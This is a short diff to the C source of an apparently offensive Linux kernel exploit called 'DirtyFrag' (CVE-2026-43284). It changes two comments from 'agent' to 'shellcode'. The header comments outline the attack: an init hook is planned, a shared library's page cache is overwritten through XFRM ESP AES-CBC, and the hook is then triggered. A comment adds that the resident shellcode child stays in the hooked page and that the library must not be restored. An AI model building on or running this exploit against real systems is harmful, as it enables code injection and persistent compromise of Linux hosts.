@@ -1,6 +1,6 @@
 // SPDX-License-Identifier: GPL-2.0-only
 // DirtyFrag (CVE-2026-43284) procedure: plan the init hook, write libbase page
-// cache through XFRM ESP AES-CBC, trigger the hook and wait for the agent mutex.
+// cache through XFRM ESP AES-CBC, trigger the hook and wait for the shellcode mutex.
 #define _GNU_SOURCE
 #include "dirtyfrag_procedure.h"
 
@@ -86,7 +86,7 @@ static int dirtyfrag_exploit(struct dirtyfrag_runtime *runtime,
     printf(fired ? "HOOK_FIRED mutex=%s\n" : "TIMEOUT waiting for %s\n",
            runtime->mutex_path);
     usleep(1000 * 1000);
-    /* agent child stays resident in the hooked page: DO NOT restore libbase */
+    /* shellcode child stays resident in the hooked page: DO NOT restore libbase */
     return fired ? 0 : 4;
 }
 
